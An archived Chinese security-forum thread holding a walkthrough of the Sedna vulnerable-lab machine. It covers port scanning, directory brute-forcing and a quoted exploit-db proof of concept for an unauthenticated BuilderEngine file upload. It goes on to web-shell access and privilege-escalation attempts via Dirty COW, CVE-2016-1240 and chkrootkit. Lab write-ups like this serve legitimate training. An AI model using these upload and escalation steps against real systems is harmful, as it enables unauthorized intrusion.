@@ -1,0 +1,225 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>Sedna靶场 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>Sedna靶场</h1>
+<div class="summary">2019-12-17　·　5 条回复　·　3,095 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2019-12-17 12:59</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>信息收集</h1>
+<h2>Nmap</h2>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/1/162b8a7150deaf202a25acbcbe04d06aabc9fe80.png" title="图片 1.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 1" loading="lazy" src="../../../uploads/default/original/2X/1/162b8a7150deaf202a25acbcbe04d06aabc9fe80.png" width="690"></a></div>
+<h3>开放端口：</h3>
+<pre><code>22 53 80 110 111 139 143 445 993 995 8080
+</code></pre>
+<h3>开放服务：</h3>
+<pre><code> OpenSSH 6.6.1p1  
+ ISC BIND 9.9.5-3
+ Apache httpd 2.4.7 Dovecot pop3d
+ Samba smbd 3.X - 4.X ssl/imaps?
+ Apache Tomcat7/Coyote JSP engine 1.1
+</code></pre>
+<h3>暴力目录探测</h3>
+<div class="">
+<table>
+<thead>
+<tr>
+<th>links</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><a href="http://192.168.88.134/blocks/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/blocks/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/files/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/files/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/modules/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/modules/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/robots.txt" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/robots.txt</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/server" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/server</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/license.txt" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/license.txt</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/themes/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/themes/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/modules/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/modules/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/core/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/core/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/fonts/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/fonts/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/helpers/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/helpers/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/language/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/language/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/libraries/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/libraries/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/themes/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/themes/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/core/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/core/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/core/compat/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/core/compat/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/core/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/core/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/fonts/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/fonts/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/fonts/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/fonts/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/helpers/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/helpers/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/helpers/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/helpers/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/language/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/language/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/language/english/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/language/english/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/language/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/language/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/libraries/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/libraries/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/libraries/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/libraries/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/core/compat/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/core/compat/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/core/compat/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/core/compat/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/mssql/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/mssql/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/mysql/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/mysql/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/odbc/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/odbc/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/language/english/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/language/english/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/language/english/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/language/english/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/mssql/" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/mssql/</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/mssql/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/mssql/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/mysql/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/mysql/index.html</a></td>
+</tr>
+<tr>
+<td><a href="http://192.168.88.134/system/database/drivers/odbc/index.html" rel="noopener noreferrer nofollow ugc">http://192.168.88.134/system/database/drivers/odbc/index.html</a></td>
+</tr>
+</tbody>
+</table>
+</div><h1>漏洞发现</h1>
+<p>根据nmap扫描出来的端口和服务看了看貌似没啥能利用的漏洞，看一下dirb都爬到了什么信息，全部看完，发现没什么思路，又仔细看了第二遍，发现</p>
+<pre><code>     http://192.168.88.134/license.txt
+</code></pre>
+<p>这个地方<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/b/bb7cb9442146771d297d66f6492a569b73b6b694.png" title="2.png" rel="noopener noreferrer nofollow ugc"><img alt="2" loading="lazy" src="../../../uploads/default/original/2X/b/bb7cb9442146771d297d66f6492a569b73b6b694.png" width="690"></a></div><br>
+看到Radian Enterprise，Enterprise貌似是企业的意思，放到google里搜索一圈，
+<p>看到Radian Enterprise，Enterprise貌似是企业的意思，放到google里搜索一圈，<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/c/c9bc46a658207bad28c5c8744f8288eb050b1897.png" title="3.png" rel="noopener noreferrer nofollow ugc"><img alt="3" loading="lazy" src="../../../uploads/default/original/2X/c/c9bc46a658207bad28c5c8744f8288eb050b1897.png" width="690"></a></div>
+<h1>漏洞利用</h1>
+<h2>初步利用</h2>
+<p>谷歌告诉我们这个的确存在漏洞，漏洞大概在BuilderEngine任意文件上传，<br>
+查看exploit-db，</p>
+<pre><code>1) Unauthenticated Unrestricted File Upload:
+	POST /themes/dashboard/assets/plugins/jquery-file-upload/server/php/
+	Vulnerable Parameter: files[]
+	We can upload test.php and reach the file via the following link:
+	/files/test.php--&gt;&lt;html&gt;&lt;body&gt;&lt;form method="post" action="http://localhost/themes/dashboard/assets/plugins/jquery-file-upload/server/php/" enctype="multipart/form-data"&gt;
+	&lt;input type="file" name="files[]" /&gt;
+	&lt;input type="submit" value="send" /&gt;&lt;/form&gt;&lt;/body&gt;&lt;/html&gt;
+</code></pre>
+<p>告诉我们，要我们把下面的代码以post方式传上去<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/1/18a7705fe9e14c2f081de0550262664e423c2e10.png" title="4.png" rel="noopener noreferrer nofollow ugc"><img alt="4" loading="lazy" src="../../../uploads/default/original/2X/1/18a7705fe9e14c2f081de0550262664e423c2e10.png" width="690"></a></div>
+<p>用蚁剑连接shell<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/1/161e106e50c8ff026a57f50081626d99807f14aa.png" title="5.png" rel="noopener noreferrer nofollow ugc"><img alt="5" loading="lazy" src="../../../uploads/default/original/2X/1/161e106e50c8ff026a57f50081626d99807f14aa.png" width="690"></a></div>
+<p>查看第一个<code>flagfbb7e6e6e88d9ae66848b9aeac6b289</code></p>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/c/c55f6cc74ffaff964b0a9deb7f950a395a7a419a.png" title="6.png" rel="noopener noreferrer nofollow ugc"><img alt="6" loading="lazy" src="../../../uploads/default/original/2X/c/c55f6cc74ffaff964b0a9deb7f950a395a7a419a.png" width="690"></a></div>
+<h2>深度利用</h2>
+<p>深入，我们发现我们的用户是www-data权限，我们cat /etc/os-release发现这个系统是ubuntu14.04.1，其实我们</p>
+<pre><code>NAME="Ubuntu"
+VERSION="14.04.1 LTS, Trusty Tahr"
+ID=ubuntu
+ID_LIKE=debian
+PRETTY_NAME="Ubuntu 14.04.1 LTS"
+VERSION_ID="14.04"
+HOME_URL="http://www.ubuntu.com/"
+SUPPORT_URL="http://help.ubuntu.com/"
+BUG_REPORT_URL=http://bugs.launchpad.net/ubuntu/
+</code></pre>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/a/a8d51deb738bad1704aa1bc4777808ea9b9872c0.png" title="7.png" rel="noopener noreferrer nofollow ugc"><img alt="7" loading="lazy" src="../../../uploads/default/original/2X/a/a8d51deb738bad1704aa1bc4777808ea9b9872c0.png" width="690"></a></div><br>
+通过seachsploit搜索相关exploit，发现可用的有脏牛，还有一个内核提权的漏洞，我们上船之后，发现编译执行无法提权，<br>
+我们根据我们之前nmap出的信息，openssh版本太高没啥可利用的漏洞，<br>
+脏牛，我们发现一祭出脏牛，吧唧就崩溃了，<br>
+apache2.4.7貌似有一个信息泄漏，我们要的是拿flag提权对吧，也没啥用，不关注了<br>
+Apachetomcat7，有一个cve-2016-1240本地提权的，exp传上去发现明明存在comcat7但是就是提不了权，继续看<br>
+我们继续google，发现可以用chkrootkit0.49提权，反弹shell监听msf利用拿flag<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/e/e62129e244363d28c199438ef7b4c539410e9dfe.png" title="8.png" rel="noopener noreferrer nofollow ugc"><img alt="8" loading="lazy" src="../../../uploads/default/original/2X/e/e62129e244363d28c199438ef7b4c539410e9dfe.png" width="690"></a></div></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span></div></article><article id="p2" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/2/28948754532f844a807ef07a31ee46d15483c8ba.png" alt=""><a class="author" href="../../../archive.html?author=cycc">cycc</a><time class="stamp">2019-12-17 14:30</time><a href="#p2" class="number">#2</a></div><div class="text"><p>大佬目录探测用的啥工具</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p3" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2019-12-17 14:32</time><a href="#p3" class="number">#3</a></div><div class="text"><p>就parrot鹦鹉自带的dirb啊</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p2">↩ 回复 #2</a></div></article><article id="p4" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/d/df45b4d20107a35ec9cc64a725bf6e9b0e701f88.jpeg" alt=""><a class="author" href="../../../archive.html?author=Thaoeu">Thaoeu</a><time class="stamp">2020-01-23 11:34</time><a href="#p4" class="number">#4</a></div><div class="text"><p>😆初来乍到，码一下</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p5" class="post"><div class="posthead"><span class="av" aria-hidden="true" style="background:hsl(123 45% 37%)">N</span><a class="author" href="../../../archive.html?author=Nadine">Nadine</a><time class="stamp">2020-02-01 11:46</time><a href="#p5" class="number">#5</a></div><div class="text"><h1>楼主能不能分享你的书签</h1></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p6" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2020-02-01 11:58</time><a href="#p6" class="number">#6</a></div><div class="text"><p>群文件中有，之前分享过，现在书签有很多隐私，脱敏很麻烦</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p5">↩ 回复 #5</a></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
